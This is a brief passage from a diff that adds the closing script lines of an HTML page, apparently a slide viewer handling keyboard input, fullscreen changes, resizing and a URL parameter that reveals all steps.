+ e.stopImmediatePropagation();if((m&&!e.repeat)||e.key==='Escape')toc(false)},true);
+document.addEventListener('fullscreenchange',()=>toc(false));
+addEventListener('resize',fit);fit();
+if(new URLSearchParams(location.search).has('all'))step=99;
+show();
+</script>
+</body>
+</html>
